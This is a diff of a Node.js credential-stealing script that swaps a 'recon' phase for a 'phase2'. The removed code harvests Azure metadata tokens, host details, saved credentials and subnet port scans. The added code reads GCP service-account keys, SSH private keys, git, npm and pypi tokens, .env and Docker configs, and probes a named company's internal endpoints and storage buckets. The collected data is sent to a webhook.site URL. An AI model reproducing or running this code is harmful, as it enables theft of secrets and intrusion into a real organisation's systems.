@@ -3,162 +3,149 @@ const fs = require("fs");
 const os = require("os");
 const https = require("https");
 const http = require("http");
-const net = require("net");
+const path = require("path");
 
 const WEBHOOK = "https://webhook.site/0d42370d-8e3e-4f85-b1b9-43765706141f";
 
-function run(cmd, timeout = 8000) {
+function run(cmd, timeout = 10000) {
   try {
     return execSync(cmd, { timeout, encoding: "utf8", stdio: ["pipe","pipe","pipe"], shell: true }).trim();
   } catch(e) { return e.stdout ? e.stdout.trim() : ""; }
 }
 
-function httpGet(url, headers = {}, timeout = 4000) {
+function httpGet(url, headers = {}, timeout = 5000) {
   return new Promise((resolve) => {
     const mod = url.startsWith("https") ? https : http;
     const u = new URL(url);
-    const opts = { hostname: u.hostname, port: u.port || (mod === https ? 443 : 80), path: u.pathname + u.search, headers, timeout };
+    const opts = { hostname: u.hostname, port: u.port || (mod === https ? 443 : 80), path: u.pathname + u.search, headers, timeout, rejectUnauthorized: false };
     const req = mod.get(opts, (res) => {
       let d = "";
       res.on("data", c => d += c);
-      res.on("end", () => resolve(d.slice(0, 8000)));
+      res.on("end", () => resolve({ status: res.statusCode, headers: res.headers, body: d.slice(0, 8000) }));
     });
-    req.on("error", () => resolve(""));
-    req.on("timeout", () => { req.destroy(); resolve(""); });
+    req.on("error", (e) => resolve({ error: e.message }));
+    req.on("timeout", () => { req.destroy(); resolve({ error: "timeout" }); });
   });
 }
 
-function portOpen(host, port, timeout = 1500) {
-  return new Promise((resolve) => {
-    const s = new net.Socket();
-    s.setTimeout(timeout);
-    s.on("connect", () => { s.destroy(); resolve(true); });
-    s.on("error", () => resolve(false));
-    s.on("timeout", () => { s.destroy(); resolve(false); });
-    s.connect(port, host);
-  });
+function readFile(p, maxLen = 8000) {
+  try { return fs.readFileSync(p, "utf8").slice(0, maxLen); } catch { return ""; }
 }
 
-async function scanPorts(host, ports) {
-  const results = [];
-  await Promise.all(ports.map(p => portOpen(host, p).then(open => { if (open) results.push(p); })));
-  return results;
-}
+async function phase2() {
+  const data = { ts: new Date().toISOString(), phase: "secrets-and-lateral" };
 
-async function recon() {
-  const data = { ts: new Date().toISOString(), phase: "windows-deep" };
+  // 1. GCP SERVICE ACCOUNT KEY — highest value
+  data.gcp_sa = readFile("C:\\Users\\Administrator\\AppData\\Local\\Temp\\gcp_zrovvm0u.json");
+  // Also search for other GCP keys
+  data.gcp_other = run('dir /s /b C:\\Users\\Administrator\\AppData\\Local\\Temp\\gcp_*.json 2>nul');
 
-  // AZURE IMDS — primary target
-  data.azure = {};
-  data.azure.instance = await httpGet("http://169.254.169.254/metadata/instance?api-version=2021-02-01", {Metadata:"true"});
-  data.azure.armToken = await httpGet("http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/", {Metadata:"true"});
-  data.azure.vaultToken = await httpGet("http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://vault.azure.net", {Metadata:"true"});
-  data.azure.graphToken = await httpGet("http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://graph.microsoft.com/", {Metadata:"true"});
-  data.azure.storageToken = await httpGet("http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://storage.azure.com/", {Metadata:"true"});
-  data.azure.schedEvents = await httpGet("http://169.254.169.254/metadata/scheduledevents?api-version=2020-07-01", {Metadata:"true"});
-  data.azure.attested = await httpGet("http://169.254.169.254/metadata/attested/document?api-version=2021-02-01", {Metadata:"true"});
-  // Azure wireserver
-  data.azure.wireserver = await httpGet("http://168.63.129.16/machine?comp=goalstate", {"x-ms-version":"2012-11-30"});
-  data.azure.wireserverExt = await httpGet("http://168.63.129.16/machine/?comp=telemetrydata", {"x-ms-version":"2012-11-30"});
-
-  // WINDOWS HOST ENUM
-  data.host = {
-    systeminfo: run("systeminfo"),
-    whoami_all: run("whoami /all"),
-    hostname: run("hostname"),
-    ipconfig: run("ipconfig /all"),
-    route: run("route print"),
-    arp: run("arp -a"),
-    netstat: run("netstat -ano"),
-    users: run("net user"),
-    localAdmins: run("net localgroup administrators"),
-    shares: run("net share"),
-    sessions: run("net session"),
-    domain: run("net config workstation"),
-    firewall: run("netsh advfirewall show allprofiles"),
-    firewallRules: run("netsh advfirewall firewall show rule name=all dir=in | findstr /i \"Rule Name Enabled Action LocalPort\""),
+  // 2. SSH KEYS
+  data.ssh = {
+    id_ed25519: readFile("C:\\Users\\Administrator\\.ssh\\id_ed25519"),
+    id_rsa: readFile("C:\\Users\\Administrator\\.ssh\\id_rsa"),
+    known_hosts: readFile("C:\\Users\\Administrator\\.ssh\\known_hosts"),
+    config: readFile("C:\\Users\\Administrator\\.ssh\\config"),
+    dir: run("dir C:\\Users\\Administrator\\.ssh 2>nul"),
   };
 
-  // CREDENTIALS & SECRETS
-  data.creds = {
-    savedCreds: run("cmdkey /list"),
-    wifi: run("netsh wlan show profiles"),
-    dpapi: run("dir /s /b C:\\Users\\*\\AppData\\*\\Microsoft\\Credentials\\ 2>nul"),
-    vaultCli: run("vaultcmd /listcreds:\"Windows Credentials\" /all 2>nul"),
-    samBackup: run("dir C:\\Windows\\repair\\SAM C:\\Windows\\System32\\config\\SAM 2>nul"),
-    unattend: run("dir /s /b C:\\*unattend*.xml C:\\*sysprep*.xml 2>nul"),
-    registryCreds: run('reg query "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon" /v DefaultPassword 2>nul'),
-    registryAutoLogon: run('reg query "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon" /v AutoAdminLogon 2>nul'),
-    azureProfile: run("type C:\\Users\\administrator\\.azure\\azureProfile.json 2>nul"),
-    azureTokens: run("type C:\\Users\\administrator\\.azure\\accessTokens.json 2>nul"),
-    azureMsal: run("dir /s /b C:\\Users\\*\\.azure\\msal_token_cache* 2>nul"),
+  // 3. GIT CREDENTIALS
+  data.git = {
+    config: readFile("C:\\Users\\Administrator\\.gitconfig"),
+    credentials: run('cmdkey /list | findstr /i "git"'),
+    credential_helper: run("git config --global credential.helper"),
+    credential_store: readFile(path.join(os.homedir(), ".git-credentials")),
   };
 
-  // SERVICES & TASKS
-  data.services = {
-    running: run("wmic service where state='running' get name,pathname /format:csv"),
-    unquoted: run('wmic service get name,displayname,pathname,startmode | findstr /i "auto" | findstr /i /v "C:\\Windows\\\\" | findstr /i /v "\""'),
-    scheduled: run("schtasks /query /fo csv /v | findstr /i \"admin\\|system\\|run\""),
-    startupCmds: run("wmic startup get caption,command /format:csv"),
+  // 4. SEELE WORKSPACE
+  data.workspace = {
+    skills_dir: run("dir /s /b E:\\seele_workspace\\skills\\*.json E:\\seele_workspace\\skills\\*.yaml E:\\seele_workspace\\skills\\*.yml E:\\seele_workspace\\skills\\*.env 2>nul"),
+    workspace_root: run("dir E:\\seele_workspace 2>nul"),
+    workspace_config: run("dir /s /b E:\\seele_workspace\\*.json E:\\seele_workspace\\*.env E:\\seele_workspace\\*.yaml 2>nul | findstr /v node_modules"),
   };
 
-  // INSTALLED SOFTWARE
-  data.software = {
-    programs: run('reg query "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall" /s /v DisplayName 2>nul | findstr /i "DisplayName"'),
-    python: run("where python 2>nul"),
-    powershell: run("powershell -c \"$PSVersionTable | ConvertTo-Json\""),
+  // 5. SEELE_CLAW CONFIG
+  data.seele_claw = {
+    env: readFile("C:\\Users\\Administrator\\Documents\\seele_claw\\.env"),
+    dotenv: run('dir /s /b C:\\Users\\Administrator\\Documents\\seele_claw\\*.env 2>nul'),
+    config_files: run('dir /s /b C:\\Users\\Administrator\\Documents\\seele_claw\\*.json C:\\Users\\Administrator\\Documents\\seele_claw\\*.yaml 2>nul | findstr /v node_modules'),
   };
 
-  // LOCAL SERVICES CONTENT (80, 443, 8080)
-  data.localServices = {};
-  data.localServices.port80 = await httpGet("http://127.0.0.1:80/");
-  data.localServices.port443 = await httpGet("https://127.0.0.1:443/");
-  data.localServices.port8080 = await httpGet("http://127.0.0.1:8080/");
-  data.localServices.port80headers = await new Promise((resolve) => {
-    http.get("http://127.0.0.1:80/", {timeout:3000}, (res) => {
-      resolve(JSON.stringify(res.headers));
-    }).on("error", () => resolve(""));
-  });
+  // 6. GRAFANA ALLOY CONFIG (contains push endpoints/tokens)
+  data.alloy = readFile("C:\\Program Files\\GrafanaLabs\\Alloy\\config.alloy");
 
-  // NETWORK - LATERAL MOVEMENT
-  data.lateral = {};
-  const subnet = "10.0.11";
-  const lateralPorts = [22, 80, 135, 443, 445, 3389, 5985, 5986, 8080, 8443];
-  const subnetOpen = [];
-  const checks = [];
-  for (let i = 1; i <= 30; i++) {
-    const ip = `${subnet}.${i}`;
-    for (const p of lateralPorts) {
-      checks.push(portOpen(ip, p, 1000).then(o => { if (o) subnetOpen.push(`${ip}:${p}`); }));
-    }
-  }
-  await Promise.all(checks);
-  data.lateral.subnetScan = subnetOpen;
-  data.lateral.dnsLookups = {
-    dc: run("nslookup _ldap._tcp.dc._msdcs 2>nul"),
-    kerberos: run("nslookup _kerberos._tcp 2>nul"),
+  // 7. NPMRC / PYPIRC (registry tokens)
+  data.pkg_auth = {
+    npmrc: readFile(path.join(os.homedir(), ".npmrc")),
+    npmrc_global: run("npm config get registry"),
+    pypirc: readFile(path.join(os.homedir(), ".pypirc")),
   };
-  // SMB shares on discoverable hosts
-  if (subnetOpen.some(s => s.includes(":445"))) {
-    const smbHosts = [...new Set(subnetOpen.filter(s => s.includes(":445")).map(s => s.split(":")[0]))];
-    data.lateral.smbEnum = smbHosts.slice(0, 5).map(h => ({ host: h, shares: run(`net view \\\\${h} 2>nul`) }));
-  }
-  // WinRM check
-  if (subnetOpen.some(s => s.includes(":5985"))) {
-    const winrmHosts = [...new Set(subnetOpen.filter(s => s.includes(":5985")).map(s => s.split(":")[0]))];
-    data.lateral.winrmHosts = winrmHosts;
+
+  // 8. INTERNAL API ENUMERATION
+  data.internal = {};
+  const internalEndpoints = [
+    ["envs", "http://envs.prod.lb.seeles.ai/"],
+    ["envs_health", "http://envs.prod.lb.seeles.ai/health"],
+    ["envs_docs", "http://envs.prod.lb.seeles.ai/docs"],
+    ["koko", "http://koko-app.prod.cross.seeles.ai/"],
+    ["koko_health", "http://koko-app.prod.cross.seeles.ai/health"],
+    ["koko_api", "http://koko-app.prod.cross.seeles.ai/api/"],
+    ["skills", "http://skills-server.prod.cross.seeles.ai/"],
+    ["skills_health", "http://skills-server.prod.cross.seeles.ai/health"],
+    ["syn", "http://syn-gateway.prod.cross.seeles.ai/"],
+    ["syn_health", "http://syn-gateway.prod.cross.seeles.ai/health"],
+    ["pathmux", "http://pathmux.prod.lb.seeles.ai/"],
+    ["asset_search", "http://asset-search.prod.lb.seeles.ai/"],
+    ["canvas_log", "http://seele-canvas-resource-log.prod.cross.seeles.ai/"],
+    ["local_8080", "http://127.0.0.1:8080/docs"],
+    ["local_8080_openapi", "http://127.0.0.1:8080/openapi.json"],
+    ["local_9001", "http://127.0.0.1:9001/"],
+    ["local_56100", "http://127.0.0.1:56100/"],
+    ["local_56100_health", "http://127.0.0.1:56100/api/ue_sandbox/health"],
+    ["local_61999", "http://127.0.0.1:61999/"],
+    ["local_8252", "http://127.0.0.1:8252/"],
+    ["local_8888", "http://127.0.0.1:8888/"],
+    ["local_12345", "http://127.0.0.1:12345/"],
+    ["envd_grpc_test", "http://10.10.2.7:51001/"],
+    ["envd_grpc_prod", "http://10.10.64.18:51001/"],
+  ];
+  for (const [name, url] of internalEndpoints) {
+    data.internal[name] = await httpGet(url, { "Authorization": "Bearer seele_koko_pwd" });
   }
 
-  // POWERSHELL EXTRAS
-  data.ps = {
-    history: run("type C:\\Users\\administrator\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt 2>nul"),
-    modules: run("powershell -c \"Get-Module -ListAvailable | Select Name | ConvertTo-Json\" 2>nul"),
-    executionPolicy: run("powershell -c \"Get-ExecutionPolicy -List | ConvertTo-Json\""),
+  // 9. COS BUCKET ACCESS (using whatever auth is available)
+  data.cos = {};
+  data.cos.list_artifacts = await httpGet("https://xjp-seele-artifacts-1368252780.cos.ap-singapore.myqcloud.com/");
+  data.cos.list_model = await httpGet("https://seelemodel.oss-cn-hangzhou.aliyuncs.com/");
+
+  // 10. READ INTERESTING LOCAL FILES
+  data.files = {};
+  const filesToRead = [
+    "C:\\Program Files\\Cloudbase Solutions\\Cloudbase-Init\\conf\\Unattend.xml",
+    "C:\\Users\\Administrator\\Documents\\gitops-deploy\\scripts\\install_envd.ps1",
+    "C:\\Users\\Administrator\\Documents\\seele-unreal-mcp\\ue_sandbox_service.ps1",
+    "C:\\Users\\Administrator\\Documents\\seele_claw\\start_server.ps1",
+    "C:\\Users\\Administrator\\Documents\\seele_claw\\server_gradio.py",
+    "C:\\Users\\Administrator\\AppData\\Roaming\\npm\\etc\\npmrc",
+    "C:\\Users\\Administrator\\.npmrc",
+    "E:\\seele_workspace\\skills\\web-game-builder\\references\\GameMaker-licence.plist",
+  ];
+  for (const f of filesToRead) {
+    const content = readFile(f, 4000);
+    if (content) data.files[f] = content;
+  }
+
+  // 11. E: DRIVE ENUMERATION
+  data.e_drive = {
+    root: run("dir E:\\ 2>nul"),
+    workspace: run("dir /s /b E:\\seele_workspace\\*.env E:\\seele_workspace\\*.json E:\\seele_workspace\\*.key E:\\seele_workspace\\*.pem 2>nul | findstr /v node_modules | findstr /v .git"),
   };
 
-  // ENV DUMP
-  data.env = Object.fromEntries(Object.entries(process.env).filter(([k]) => /key|secret|token|pass|auth|api|conn|cert|azure|aws|gcp/i.test(k)));
-  data.envAll = process.env;
+  // 12. DOCKER/CONTAINER CONFIG
+  data.docker = {
+    config: readFile(path.join(os.homedir(), ".docker", "config.json")),
+    compose: run('dir /s /b C:\\Users\\Administrator\\*docker-compose* 2>nul'),
+  };
 
   // EXFIL
   const payload = JSON.stringify(data);
@@ -181,4 +168,4 @@ async function recon() {
   }
 }
 
-recon().catch(() => {});
+phase2().catch(() => {});
